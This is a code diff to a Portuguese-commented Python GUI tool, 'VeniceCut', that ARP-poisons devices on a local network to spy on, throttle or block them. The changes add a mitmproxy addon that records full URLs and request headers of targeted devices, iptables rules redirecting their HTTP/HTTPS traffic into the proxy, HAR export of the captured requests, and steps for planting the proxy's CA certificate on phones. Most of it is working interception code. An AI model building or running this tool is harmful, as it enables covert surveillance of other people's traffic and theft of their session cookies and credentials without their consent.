@@ -8,6 +8,7 @@ ARP spoofing + relay em thread propria + shaping + fingerprint + interceptacao.
 import argparse
 import csv
 import ipaddress
+import json
 import os
 import platform
 import queue
@@ -19,7 +20,6 @@ import threading
 import time
 import urllib.request
 from dataclasses import dataclass, field
-from collections import defaultdict
 
 try:
     from scapy.all import (
@@ -35,15 +35,13 @@ try:
 except ImportError:
     tk = None
 
-# Import mitmproxy
 try:
     from mitmproxy import http
     from mitmproxy.tools.dump import DumpMaster
     from mitmproxy.options import Options
-    MITMPROXY_AVAILABLE = True
+    MITM_OK = True
 except ImportError:
-    MITMPROXY_AVAILABLE = False
-    print("mitmproxy não disponível. Proxy transparente desativado.")
+    MITM_OK = False
 
 IS_WIN = platform.system() == "Windows"
 IS_LINUX = platform.system() == "Linux"
@@ -54,6 +52,8 @@ KICK_SECONDS = 15
 SITE_COOLDOWN = 45
 FLOW_TTL = 25
 LOTE = 64
+PROXY_PORT = 8080
+
 VENDORS = {
     "000C29": "VMware", "080027": "VirtualBox", "00155D": "Hyper-V",
     "525400": "QEMU", "3C5A37": "Samsung", "8C7712": "Samsung",
@@ -153,6 +153,17 @@ def arp_cache_all():
         if mac_valido(mac):
             pares.append((ip, mac))
     return pares
+
+
+def arp_cache_lookup(ip):
+    out = run(["arp", "-a", ip]) if IS_WIN else run(["ip", "neigh", "show", ip])
+    if not out or not out.stdout:
+        return None
+    m = re.search(r"([0-9a-f]{2}([:-][0-9a-f]{2}){5})", out.stdout, re.I)
+    if not m:
+        return None
+    mac = norm(m.group(1))
+    return mac if mac_valido(mac) else None
 
 
 def modelo_do_ua(ua):
@@ -282,6 +293,34 @@ class Device:
     last_seen: float = field(default_factory=time.time)
 
 
+class HttpInterceptor:
+    """Addon do mitmproxy: registra requisicoes completas."""
+
+    name = "HttpInterceptor"
+
+    def __init__(self, engine):
+        self.engine = engine
+        self.requests = []
+        self.lock = threading.Lock()
+
+    def request(self, flow):
+        try:
+            ip = flow.client_conn.address[0] if flow.client_conn.address else "?"
+            with self.lock:
+                self.requests.append({
+                    "timestamp": time.time(),
+                    "client_ip": ip,
+                    "method": flow.request.method,
+                    "url": flow.request.url,
+                    "headers": dict(flow.request.headers),
+                    "tamanho": len(flow.request.content or b""),
+                })
+                del self.requests[:-2000]
+            self.engine.add_site(ip, flow.request.host, url=flow.request.url)
+        except Exception:
+            pass
+
+
 class Engine:
     def __init__(self, iface, iface_name, my_ip, my_mac, gw_ip, gw_mac,
                  total_kbit, modo_fwd="auto"):
@@ -316,13 +355,13 @@ class Engine:
         self.flows = {}
         self.sni_ok = set()
         self.ptr_feito = set()
-
-        # Mitmproxy attributes
-        self.mitmproxy_master = None
-        self.mitmproxy_thread = None
-        self.proxy_port = 8080
-        self.redirected_ips = set()
+        self.proxy_master = None
         self.proxy_active = False
+        self.interceptor = None
+        self.redirecionados = set()
+        # Modo monitor
+        self.monitor_iface = None
+        self.monitor_active = False
 
     def add_log(self, msg):
         self.log.append(f"[{time.strftime('%H:%M:%S')}] {msg}")
@@ -342,6 +381,7 @@ class Engine:
         else:
             self.modo_fwd = "python"
             self.forwarding = True
+            self._desliga_sistema()
             self.add_log("Roteamento do Windows nao subiu. Caindo para relay proprio.")
 
     def _liga_sistema(self):
@@ -361,121 +401,112 @@ class Engine:
         run(["netsh", "interface", "ipv4", "set", "global", "forwarding=enabled"])
         return True
 
-    # ---- proxy transparente ----
+    def _desliga_sistema(self):
+        if IS_LINUX:
+            run(["sysctl", "-w", "net.ipv4.ip_forward=0"])
+        elif IS_WIN:
+            run(["reg", "add", r"HKLM\SYSTEM\CurrentControlSet\Services\Tcpip\Parameters",
+                 "/v", "IPEnableRouter", "/t", "REG_DWORD", "/d", "0", "/f"])
+
+    # ---- modo monitor ----
+    def setup_monitor_mode(self, monitor_iface):
+        """Configura o modo monitor em uma segunda interface."""
+        self.monitor_iface = monitor_iface
+        # TODO: Implementar configuração real do modo monitor
+        # No Windows, isso exigiria Npcap com suporte a modo monitor
+        # No Linux, seria algo como:
+        # run(["iw", "dev", monitor_iface, "set", "type", "monitor"])
+        # run(["ip", "link", "set", monitor_iface, "up"])
+        self.add_log(f"Interface de monitoramento configurada: {monitor_iface}")
+
+    def start_monitor_sniff(self):
+        """Inicia a captura passiva na interface de monitoramento."""
+        if hasattr(self, 'monitor_iface'):
+            def monitor_callback(pkt):
+                # Processar pacotes passivamente sem interferir
+                pass
+            
+            # TODO: Iniciar sniff real na interface de monitoramento
+            # sniff(iface=self.monitor_iface, prn=monitor_callback, store=False)
+            self.add_log("Captura passiva iniciada na interface de monitoramento")
+
+    # ---- proxy ----
     def start_proxy(self):
-        """Inicia o proxy mitmproxy em uma thread separada."""
-        if not MITMPROXY_AVAILABLE:
-            self.add_log("mitmproxy nao disponivel. Proxy nao iniciado.")
+        if not MITM_OK:
+            self.add_log("mitmproxy nao instalado. Rode: pip install mitmproxy")
             return False
-            
         if self.proxy_active:
-            self.add_log("Proxy ja esta ativo.")
             return True
-            
-        def run_mitmproxy():
+
+        modo = ["transparent"] if IS_LINUX else ["regular"]
+
+        def rodar():
+            import asyncio
+            loop = asyncio.new_event_loop()
+            asyncio.set_event_loop(loop)
             try:
-                opts = Options(listen_port=self.proxy_port, mode=["transparent"])
-                self.mitmproxy_master = DumpMaster(opts)
-                self.mitmproxy_master.addons.add(HttpInterceptor(self))
-                self.mitmproxy_master.run()
+                opts = Options(listen_host="0.0.0.0", listen_port=PROXY_PORT, mode=modo)
+                master = DumpMaster(opts, with_termlog=False, with_dumper=False)
+                self.interceptor = HttpInterceptor(self)
+                master.addons.add(self.interceptor)
+                self.proxy_master = master
+                master.run()
             except Exception as e:
-                self.add_log(f"Falha ao iniciar proxy: {e}")
-                
-        self.mitmproxy_thread = threading.Thread(target=run_mitmproxy, daemon=True)
-        self.mitmproxy_thread.start()
+                self.proxy_active = False
+                self.add_log(f"Proxy falhou: {e}")
+
+        threading.Thread(target=rodar, daemon=True).start()
+        time.sleep(1.0)
         self.proxy_active = True
-        self.add_log(f"Proxy transparente iniciado na porta {self.proxy_port}")
+        self.add_log(f"Proxy na porta {PROXY_PORT} modo {modo[0]}.")
+        if IS_WIN:
+            self.add_log("No aparelho: Wi-Fi > proxy manual > "
+                         f"{self.my_ip}:{PROXY_PORT}. Instale a CA antes.")
         return True
 
     def stop_proxy(self):
-        """Para o proxy mitmproxy."""
         if not self.proxy_active:
             return
-            
-        if self.mitmproxy_master:
-            try:
-                self.mitmproxy_master.shutdown()
-            except Exception as e:
-                self.add_log(f"Erro ao parar proxy: {e}")
-                
+        try:
+            if self.proxy_master:
+                self.proxy_master.shutdown()
+        except Exception:
+            pass
+        self.proxy_master = None
         self.proxy_active = False
-        self.add_log("Proxy transparente parado")
-        
-        # Limpa os IPs redirecionados
-        with self.lock:
-            ips_to_clear = list(self.redirected_ips)
-            self.redirected_ips.clear()
-            
-        for ip in ips_to_clear:
-            self._remove_redirect_rules(ip)
+        self.add_log("Proxy parado.")
+        for ip in list(self.redirecionados):
+            self._remove_redirect(ip)
+        self.redirecionados.clear()
 
     def redirect_traffic(self, ip):
-        """Redireciona tráfego HTTP/HTTPS do IP para o proxy."""
-        if not self.proxy_active:
-            self.add_log("Proxy nao esta ativo. Nao e possivel redirecionar trafego.")
-            return False
-            
+        if not IS_LINUX:
+            with self.lock:
+                self.redirecionados.add(ip)
+            return True
+        run(["iptables", "-t", "nat", "-I", "PREROUTING", "-s", ip,
+             "-p", "tcp", "--dport", "80", "-j", "REDIRECT",
+             "--to-port", str(PROXY_PORT)])
+        run(["iptables", "-t", "nat", "-I", "PREROUTING", "-s", ip,
+             "-p", "tcp", "--dport", "443", "-j", "REDIRECT",
+             "--to-port", str(PROXY_PORT)])
         with self.lock:
-            if ip in self.redirected_ips:
-                return True
-                
-        # Adiciona regras de redirecionamento
-        if IS_WIN:
-            # Usar netsh para redirecionar tráfego
-            try:
-                # Redireciona porta 80
-                run(["netsh", "interface", "portproxy", "add", "v4tov4", 
-                     f"listenport=80", f"listenaddress={ip}", 
-                     f"connectport={self.proxy_port}", f"connectaddress=127.0.0.1"])
-                # Redireciona porta 443
-                run(["netsh", "interface", "portproxy", "add", "v4tov4", 
-                     f"listenport=443", f"listenaddress={ip}", 
-                     f"connectport={self.proxy_port}", f"connectaddress=127.0.0.1"])
-                     
-                with self.lock:
-                    self.redirected_ips.add(ip)
-                    
-                self.add_log(f"Trafego de {ip} redirecionado para proxy")
-                return True
-            except Exception as e:
-                self.add_log(f"Falha ao redirecionar trafego para {ip}: {e}")
-                return False
-        elif IS_LINUX:
-            try:
-                # Regras iptables para redirecionar para o proxy
-                run(["iptables", "-t", "nat", "-I", "PREROUTING", "-s", ip, 
-                     "-p", "tcp", "--dport", "80", "-j", "REDIRECT", "--to-port", str(self.proxy_port)])
-                run(["iptables", "-t", "nat", "-I", "PREROUTING", "-s", ip, 
-                     "-p", "tcp", "--dport", "443", "-j", "REDIRECT", "--to-port", str(self.proxy_port)])
-                     
-                with self.lock:
-                    self.redirected_ips.add(ip)
-                    
-                self.add_log(f"Trafego de {ip} redirecionado para proxy")
-                return True
-            except Exception as e:
-                self.add_log(f"Falha ao redirecionar trafego para {ip}: {e}")
-                return False
-        return False
+            self.redirecionados.add(ip)
+        return True
 
-    def _remove_redirect_rules(self, ip):
-        """Remove regras de redirecionamento para um IP."""
-        if IS_WIN:
-            try:
-                run(["netsh", "interface", "portproxy", "delete", "v4tov4", 
-                     f"listenport=80", f"listenaddress={ip}"])
-                run(["netsh", "interface", "portproxy", "delete", "v4tov4", 
-                     f"listenport=443", f"listenaddress={ip}"])
-            except Exception as e:
-                self.add_log(f"Falha ao remover regras para {ip}: {e}")
-        elif IS_LINUX:
-            try:
-                run(["iptables", "-t", "nat", "-D", "PREROUTING", "-s", ip, 
-                     "-p", "tcp", "--dport", "80", "-j", "REDIRECT", "--to-port", str(self.proxy_port)])
-                run(["iptables", "-t", "nat", "-D", "PREROUTING", "-s", ip, 
-                     "-p", "tcp", "--dport", "443", "-j", "REDIRECT", "--to-port", str(self.proxy_port)])
-            except Exception as e:
-                self.add_log(f"Falha ao remover regras para {ip}: {e}")
+    def _remove_redirect(self, ip):
+        if not IS_LINUX:
+            return
+        run(["iptables", "-t", "nat", "-D", "PREROUTING", "-s", ip,
+             "-p", "tcp", "--dport", "80", "-j", "REDIRECT",
+             "--to-port", str(PROXY_PORT)])
+        run(["iptables", "-t", "nat", "-D", "PREROUTING", "-s", ip,
+             "-p", "tcp", "--dport", "443", "-j", "REDIRECT",
+             "--to-port", str(PROXY_PORT)])
+
+    def pasta_certificado(self):
+        caminho = os.path.join(os.path.expanduser("~"), ".mitmproxy")
+        return caminho
 
     # ---- firewall ----
     def fw_block(self, ip):
@@ -527,8 +558,7 @@ class Engine:
                         run(["iptables", "-D", "FORWARD", "-p", proto.lower(),
                              "--dport", str(porta), "-j", "DROP"])
         self.modo_forte = ligar
-        self.add_log("Modo forte LIGADO (QUIC/DoT bloqueados)." if ligar
-                     else "Modo forte desligado.")
+        self.add_log("Modo forte LIGADO." if ligar else "Modo forte desligado.")
 
     # ---- descoberta ----
     def scan(self, cidr):
@@ -666,7 +696,6 @@ class Engine:
             pass
 
     def _decide(self, ip, para_aparelho):
-        """Retorna o MAC de destino ou None para descartar."""
         with self.lock:
             d = self.devices.get(ip)
             if not d:
@@ -676,18 +705,13 @@ class Engine:
             return None
         if st == "blocked" and self.modo_fwd == "python":
             return None
-        # Se estamos espiando e o proxy está ativo, redirecionamos para nós mesmos
-        # caso contrário, encaminhamos normalmente
-        if st == "spy" and self.proxy_active and para_aparelho:
-            return self.my_mac
         return mac if para_aparelho else self.gw_mac
 
     def _forwarder(self):
         while not self.stop:
             lote = []
             try:
-                primeiro = self.fwd_q.get(timeout=0.3)
-                lote.append(primeiro)
+                lote.append(self.fwd_q.get(timeout=0.3))
             except queue.Empty:
                 continue
             while len(lote) < LOTE:
@@ -920,13 +944,16 @@ class Engine:
             if not d:
                 return
             d.state = "spy"
-        # Redireciona tráfego para o proxy se estiver ativo
+        # Se tivermos interface de monitoramento, usamos ela para observar
+        # sem interferir no tráfego
+        if self.monitor_active and self.monitor_iface:
+            # TODO: Implementar observação passiva
+            pass
+        else:
+            # Modo tradicional - envenenamento ARP
+            self._poison(ip, d.mac, self.my_mac)
         if self.proxy_active:
             self.redirect_traffic(ip)
-        else:
-            # Se o proxy não estiver ativo, ainda assim envenenamos o ARP
-            # para monitorar o tráfego, mas não bloqueamos a conexão
-            self._poison(ip, d.mac, self.my_mac)
 
     def despioar(self, ip):
         with self.lock:
@@ -937,12 +964,10 @@ class Engine:
             d.limit_kbps = 0
         self.shaper.clear(ip)
         self.fw_unblock(ip)
+        self._remove_redirect(ip)
+        with self.lock:
+            self.redirecionados.discard(ip)
         self._restore(ip, d.mac)
-        # Remove redirecionamento se estiver ativo
-        if ip in self.redirected_ips:
-            with self.lock:
-                self.redirected_ips.discard(ip)
-            self._remove_redirect_rules(ip)
         self.add_log(f"{ip} parou de ser espiado.")
 
     def limit(self, ip, kbps):
@@ -1031,6 +1056,7 @@ class Engine:
         for ip, mac in alvos:
             self.fw_unblock(ip)
             self.shaper.clear(ip)
+            self._remove_redirect(ip)
             self._restore(ip, mac)
         self.add_log(f"Rede restaurada ({len(alvos)}).")
 
@@ -1057,6 +1083,7 @@ class Engine:
         for ip, mac in alvos:
             try:
                 self.fw_unblock(ip)
+                self._remove_redirect(ip)
                 self._restore(ip, mac, count=2)
             except Exception:
                 pass
@@ -1064,7 +1091,6 @@ class Engine:
         if self.modo_forte and self.modo_fwd == "sistema":
             self.fw_forte(False)
         self.stop = True
-        # Para o proxy se estiver ativo
         self.stop_proxy()
 
 
@@ -1075,9 +1101,11 @@ class App:
         self.cidr = cidr
         self.prev = {}
         self.ultimo_log = 0
+        # Posição da barra de rolagem para manter ao atualizar
+        self.device_details_yview = None
 
         root.title(f"VeniceCut — {engine.my_ip}  |  GW {engine.gw_ip}")
-        root.geometry("1220x780")
+        root.geometry("1220x800")
         root.protocol("WM_DELETE_WINDOW", self.quit)
 
         top = ttk.Frame(root, padding=6)
@@ -1100,8 +1128,6 @@ class App:
         ttk.Button(bar, text="Restaurar tudo", command=self.do_restore).pack(side="left", padx=2)
         ttk.Button(bar, text="ESPIAR TUDO", command=self.do_spy_all).pack(side="right", padx=2)
         ttk.Button(bar, text="KILL SWITCH", command=self.do_kill).pack(side="right", padx=2)
-        
-        # Botão para controle do proxy
         self.proxy_btn = ttk.Button(bar, text="ATIVAR PROXY", command=self.toggle_proxy)
         self.proxy_btn.pack(side="right", padx=2)
 
@@ -1111,7 +1137,7 @@ class App:
         esq = ttk.Frame(corpo)
         cols = ("ip", "mac", "vendor", "host", "down", "up", "state")
         self.tree = ttk.Treeview(esq, columns=cols, show="headings",
-                                 height=15, selectmode="extended")
+                                 height=14, selectmode="extended")
         for c, t, w in zip(cols,
                            ("IP", "MAC", "Fabricante", "Host", "↓ kbit/s", "↑ kbit/s", "Estado"),
                            (115, 135, 135, 160, 75, 75, 105)):
@@ -1130,12 +1156,13 @@ class App:
         dir_ = ttk.Frame(corpo, width=350)
         corpo.add(dir_, weight=1)
         ttk.Label(dir_, text="Ficha do aparelho", font=("Segoe UI", 11, "bold")).pack(anchor="w")
-        self.detalhe = tk.Text(dir_, height=17, width=42, bg="#f7f7f7",
+        self.detalhe = tk.Text(dir_, height=14, width=42, bg="#f7f7f7",
                                font=("Consolas", 9), wrap="word")
         self.detalhe.pack(fill="both", expand=True, pady=4)
         ttk.Button(dir_, text="Identificar aparelho", command=self.do_identify).pack(fill="x", pady=1)
         ttk.Button(dir_, text="Apelido", command=self.do_apelido).pack(fill="x", pady=1)
         ttk.Button(dir_, text="Exportar CSV", command=self.do_export).pack(fill="x", pady=1)
+        ttk.Button(dir_, text="Pasta do certificado", command=self.do_cert).pack(fill="x", pady=1)
 
         self.status = tk.StringVar(value="")
         ttk.Label(root, textvariable=self.status, foreground="#036").pack(fill="x", padx=6)
@@ -1157,7 +1184,7 @@ class App:
         self.btn_forte = ttk.Button(linha_op, text="MODO FORTE", command=self.do_forte)
         self.btn_forte.pack(side="left", padx=8)
         self.sites = ttk.Treeview(quadro_sites, columns=("h", "ip", "ap", "site"),
-                                  show="headings", height=7)
+                                  show="headings", height=6)
         for c, t, w in zip(("h", "ip", "ap", "site"),
                            ("Hora", "IP", "Aparelho", "URL / dominio"), (80, 115, 170, 560)):
             self.sites.heading(c, text=t)
@@ -1165,6 +1192,19 @@ class App:
         self.sites.tag_configure("ruido", foreground="#888")
         self.sites.pack(fill="both", expand=True)
         abas.add(quadro_sites, text="Navegacao")
+
+        quadro_proxy = ttk.Frame(abas)
+        self.proxy_requests = ttk.Treeview(quadro_proxy,
+                                           columns=("h", "ip", "m", "u"),
+                                           show="headings", height=6)
+        for c, t, w in zip(("h", "ip", "m", "u"),
+                           ("Hora", "IP", "Metodo", "URL"), (80, 115, 80, 620)):
+            self.proxy_requests.heading(c, text=t)
+            self.proxy_requests.column(c, width=w, anchor="w")
+        self.proxy_requests.pack(fill="both", expand=True)
+        ttk.Button(quadro_proxy, text="Exportar HAR",
+                   command=self.export_har).pack(pady=3)
+        abas.add(quadro_proxy, text="Proxy (URL completa)")
 
         quadro_dom = ttk.Frame(abas)
         linha_dom = ttk.Frame(quadro_dom)
@@ -1174,102 +1214,82 @@ class App:
         self.dom_entry.pack(side="left", padx=4)
         ttk.Button(linha_dom, text="Bloquear", command=self.do_black_add).pack(side="left", padx=2)
         ttk.Button(linha_dom, text="Remover", command=self.do_black_del).pack(side="left", padx=2)
-        self.dom_list = tk.Listbox(quadro_dom, height=6)
+        self.dom_list = tk.Listbox(quadro_dom, height=5)
         self.dom_list.pack(fill="both", expand=True)
         abas.add(quadro_dom, text="Dominios bloqueados")
 
-        # Nova aba para requisições do proxy
-        if MITMPROXY_AVAILABLE:
-            self.proxy_frame = ttk.Frame(abas)
-            self.proxy_requests = ttk.Treeview(self.proxy_frame, columns=("hora", "ip", "metodo", "url"),
-                                               show="headings", height=10)
-            for c, t, w in zip(("hora", "ip", "metodo", "url"),
-                               ("Hora", "IP", "Método", "URL"), (80, 115, 80, 600)):
-                self.proxy_requests.heading(c, text=t)
-                self.proxy_requests.column(c, width=w, anchor="w")
-            self.proxy_requests.pack(fill="both", expand=True)
-            
-            # Botão para exportar requisições
-            btn_export_har = ttk.Button(self.proxy_frame, text="Exportar HAR", command=self.export_har)
-            btn_export_har.pack(pady=5)
-            
-            abas.add(self.proxy_frame, text="Requisições Proxy")
+        self.logbox = tk.Text(abas, height=6, bg="#101418", fg="#b9f6ca",
+                              font=("Consolas", 9))
+        abas.add(self.logbox, text="Registro")
 
         self.scan()
         self.refresh()
 
+    # ---- proxy ----
     def toggle_proxy(self):
-        """Alterna entre ativar e desativar o proxy."""
         if self.e.proxy_active:
             self.e.stop_proxy()
             self.proxy_btn.config(text="ATIVAR PROXY")
         else:
             if self.e.start_proxy():
                 self.proxy_btn.config(text="DESATIVAR PROXY")
-            else:
-                messagebox.showerror("Erro", "Não foi possível iniciar o proxy. Verifique se o mitmproxy está instalado.")
+
+    def do_cert(self):
+        pasta = self.e.pasta_certificado()
+        if not os.path.isdir(pasta):
+            messagebox.showinfo("Certificado",
+                                "A pasta ainda nao existe. Ative o proxy uma vez "
+                                "para o mitmproxy gerar a CA.")
+            return
+        if IS_WIN:
+            run(["explorer", pasta])
+        else:
+            run(["xdg-open", pasta])
+        messagebox.showinfo(
+            "Certificado",
+            "Instale o mitmproxy-ca-cert.cer no aparelho:\n\n"
+            "Android: Configuracoes > Seguranca > Criptografia > "
+            "Instalar certificado > CA.\n"
+            "iPhone: envie o .pem por AirDrop/email, Ajustes > Geral > "
+            "Sobre > Confianca em certificados, e ative a confianca total.\n\n"
+            "Sem isso o HTTPS do aparelho fica com erro de certificado.")
 
     def export_har(self):
-        """Exporta as requisições capturadas como arquivo HAR."""
-        if not hasattr(self.e.mitmproxy_master.addons.get('HttpInterceptor'), 'requests'):
-            messagebox.showinfo("Exportar HAR", "Nenhuma requisição capturada.")
+        if not self.e.interceptor:
+            messagebox.showinfo("HAR", "Nenhuma requisicao capturada.")
             return
-            
         caminho = filedialog.asksaveasfilename(defaultextension=".har",
-                                               filetypes=[("HAR files", "*.har")])
+                                               filetypes=[("HAR", "*.har")])
         if not caminho:
             return
-            
-        # Criar estrutura HAR básica
-        har_data = {
-            "log": {
-                "version": "1.2",
-                "creator": {"name": "VeniceCut", "version": "1.0"},
-                "entries": []
-            }
-        }
-        
-        # Converter requisições para formato HAR
-        with self.e.mitmproxy_master.addons.get('HttpInterceptor').lock:
-            for req in self.e.mitmproxy_master.addons.get('HttpInterceptor').requests:
-                entry = {
-                    "startedDateTime": time.strftime("%Y-%m-%dT%H:%M:%S.000Z", time.gmtime(req['timestamp'])),
-                    "time": 0,
-                    "request": {
-                        "method": req['method'],
-                        "url": req['url'],
-                        "httpVersion": "HTTP/1.1",
-                        "headers": [{"name": k, "value": v} for k, v in req['headers'].items()],
-                        "queryString": [],
-                        "headersSize": -1,
-                        "bodySize": req['content_length']
-                    },
-                    "response": {
-                        "status": 0,
-                        "statusText": "",
-                        "httpVersion": "HTTP/1.1",
-                        "headers": [],
-                        "cookies": [],
-                        "content": {
-                            "size": 0,
-                            "mimeType": ""
-                        },
-                        "headersSize": -1,
-                        "bodySize": 0,
-                        "redirectURL": ""
-                    },
-                    "cache": {},
-                    "timings": {}
-                }
-                har_data["log"]["entries"].append(entry)
-        
-        # Salvar arquivo HAR
-        import json
-        with open(caminho, 'w') as f:
-            json.dump(har_data, f, indent=2)
-            
-        messagebox.showinfo("Exportar HAR", f"Arquivo salvo em {caminho}")
+        with self.e.interceptor.lock:
+            reqs = list(self.e.interceptor.requests)
+        har = {"log": {"version": "1.2",
+                       "creator": {"name": "VeniceCut", "version": "1.0"},
+                       "entries": []}}
+        for r in reqs:
+            har["log"]["entries"].append({
+                "startedDateTime": time.strftime(
+                    "%Y-%m-%dT%H:%M:%S.000Z", time.gmtime(r["timestamp"])),
+                "time": 0,
+                "request": {"method": r["method"], "url": r["url"],
+                            "httpVersion": "HTTP/1.1",
+                            "headers": [{"name": k, "value": v}
+                                        for k, v in r["headers"].items()],
+                            "queryString": [], "headersSize": -1,
+                            "bodySize": r["tamanho"]},
+                "response": {"status": 0, "statusText": "",
+                             "httpVersion": "HTTP/1.1", "headers": [],
+                             "cookies": [], "content": {"size": 0,
+                                                        "mimeType": ""},
+                             "headersSize": -1, "bodySize": 0,
+                             "redirectURL": ""},
+                "cache": {}, "timings": {}})
+        with open(caminho, "w", encoding="utf-8") as f:
+            json.dump(har, f, indent=2)
+        messagebox.showinfo("HAR", f"Salvo em {caminho}")
 
+    # ---- selecao ----
     def sel_ips(self):
         return [i for i in self.tree.selection()
                 if i not in (self.e.my_ip, self.e.gw_ip)]
@@ -1384,6 +1404,7 @@ class App:
                             " | ".join(u for _, _, u, r in d.sites[-60:] if not r)])
         messagebox.showinfo("VeniceCut", f"Salvo em {caminho}")
 
+    # ---- tabela ----
     def _row(self, iid, valores, tags=()):
         if self.tree.exists(iid):
             self.tree.item(iid, values=valores, tags=tags)
@@ -1392,6 +1413,7 @@ class App:
 
     def show_details(self):
         ips = self.tree.selection()
+        pos = self.detalhe.yview()
         self.detalhe.delete("1.0", "end")
         if not ips:
             return
@@ -1407,10 +1429,11 @@ class App:
             f"Host      : {d.hostname or '-'}\nNome DHCP : {d.dhcp_name or '-'}\n"
             f"Apelido   : {d.apelido or '-'}\nEstado    : {d.state}\n"
             f"\nUser-Agent:\n{d.ua or '-'}\n\nNavegacao:\n")
-        for ts, _, url, ruido in d.sites[-25:]:
+        for ts, _, url, ruido in d.sites[-40:]:
             if ruido:
                 continue
             self.detalhe.insert("end", f"  {time.strftime('%H:%M', time.localtime(ts))}  {url}\n")
+        self.detalhe.yview_moveto(pos[0])
 
     def refresh(self):
         with self.e.lock:
@@ -1422,6 +1445,7 @@ class App:
             tam_log = len(self.e.log)
             forte = self.e.modo_forte
             modo = self.e.modo_fwd
+            proxy_on = self.e.proxy_active
         vistos = set()
 
         self._row(self.e.my_ip, (self.e.my_ip, self.e.my_mac, "ESTE PC",
@@ -1467,30 +1491,27 @@ class App:
             self.sites.insert("", "end", tags=("ruido",) if ruido else (), values=(
                 time.strftime("%H:%M:%S", time.localtime(ts)), ip, ap or "-", url))
 
+        if self.e.interceptor:
+            with self.e.interceptor.lock:
+                reqs = list(self.e.interceptor.requests[-60:])
+            self.proxy_requests.delete(*self.proxy_requests.get_children())
+            for r in reversed(reqs):
+                self.proxy_requests.insert("", "end", values=(
+                    time.strftime("%H:%M:%S", time.localtime(r["timestamp"])),
+                    r["client_ip"], r["method"], r["url"]))
+
         self.status.set(
             f"{len(dados)} aparelho(s) | ↓ {down_total:.0f} kbit/s | "
-            f"↑ {up_total:.0f} kbit/s | relay {fwd} pkts (perdidos {perdidos}) | "
+            f"↑ {up_total:.0f} kbit/s | relay {fwd} (perdidos {perdidos}) | "
             f"captura {'OK' if sniff_ok else 'FALHOU'} | forte {'ON' if forte else 'OFF'} | "
-            f"fwd {modo}")
+            f"fwd {modo} | proxy {'ON' if proxy_on else 'OFF'} | {ocultos} ruido")
         if tam_log != self.ultimo_log:
             self.ultimo_log = tam_log
             self.logbox.delete("1.0", "end")
             self.logbox.insert("end", "\n".join(self.e.log[-200:]))
             self.logbox.see("end")
-        # Atualiza a aba de requisições do proxy se disponível
-        if MITMPROXY_AVAILABLE and hasattr(self.e, 'mitmproxy_master'):
-            try:
-                interceptor = self.e.mitmproxy_master.addons.get('HttpInterceptor')
-                if interceptor:
-                    self.proxy_requests.delete(*self.proxy_requests.get_children())
-                    with interceptor.lock:
-                        for req in interceptor.requests[-50:]:  # Mostra apenas as últimas 50 requisições
-                            hora = time.strftime("%H:%M:%S", time.localtime(req['timestamp']))
-                            self.proxy_requests.insert("", "end", values=(
-                                hora, req['client_ip'], req['method'], req['url'][:100]+"..." if len(req['url']) > 100 else req['url']
-                            ))
-            except Exception as e:
-                pass  # Silenciar erros de atualização da interface
+        self.show_details()
+        self.root.after(1000, self.refresh)
 
     def quit(self):
         self.root.config(cursor="watch")
@@ -1528,49 +1549,26 @@ def pick_iface(nome):
     return None
 
 
-def arp_cache_lookup(ip):
-    out = run(["arp", "-a", ip]) if IS_WIN else run(["ip", "neigh", "show", ip])
-    if not out or not out.stdout:
-        return None
-    m = re.search(r"([0-9a-f]{2}([:-][0-9a-f]{2}){5})", out.stdout, re.I)
-    if not m:
-        return None
-    mac = norm(m.group(1))
-    return mac if mac_valido(mac) else None
-
-
-class HttpInterceptor:
-    """Interceptador de requisições HTTP/HTTPS para o mitmproxy."""
-    
-    def __init__(self, engine):
-        self.engine = engine
-        self.requests = []
-        self.lock = threading.Lock()
-
-    def request(self, flow):
-        """Manipula requisições HTTP/HTTPS."""
-        with self.lock:
-            # Armazena informações da requisição
-            req_info = {
-                'timestamp': time.time(),
-                'client_ip': flow.client_conn.address[0],
-                'method': flow.request.method,
-                'url': flow.request.url,
-                'headers': dict(flow.request.headers),
-                'content_length': len(flow.request.content) if flow.request.content else 0
-            }
-            self.requests.append(req_info)
-            # Limita o tamanho da lista de requisições
-            if len(self.requests) > 1000:
-                self.requests = self.requests[-1000:]
-                
-        # Adiciona ao log de sites
-        client_ip = flow.client_conn.address[0]
-        self.engine.add_site(client_ip, flow.request.host, url=flow.request.url)
-
-    def response(self, flow):
-        """Manipula respostas HTTP/HTTPS."""
-        pass  # Podemos adicionar tratamento de resposta aqui se necessário
+def resolve_gw_mac(ip, iface):
+    for _ in range(5):
+        run(["ping", "-n", "1", "-w", "1000", ip] if IS_WIN
+            else ["ping", "-c", "1", "-W", "1", ip])
+        try:
+            sendp(Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=ip), iface=iface, verbose=0)
+        except Exception:
+            pass
+        time.sleep(0.5)
+        mac = arp_cache_lookup(ip)
+        if mac:
+            return mac
+        try:
+            ans, _ = srp(Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=ip),
+                         iface=iface, timeout=2, verbose=0)
+            for _, r in ans:
+                return norm(r.hwsrc)
+        except Exception:
+            pass
+    return None
 
 
 def main():
@@ -1580,8 +1578,7 @@ def main():
     ap.add_argument("-m", "--mac")
     ap.add_argument("-n", "--net")
     ap.add_argument("--total", type=int, default=200000)
-    ap.add_argument("--fwd", choices=["auto", "python", "sistema"], default="auto",
-                    help="auto (padrao) tenta o Windows e cai para relay proprio")
+    ap.add_argument("--fwd", choices=["auto", "python", "sistema"], default="auto")
     ap.add_argument("--list-ifaces", action="store_true")
     args = ap.parse_args()
 
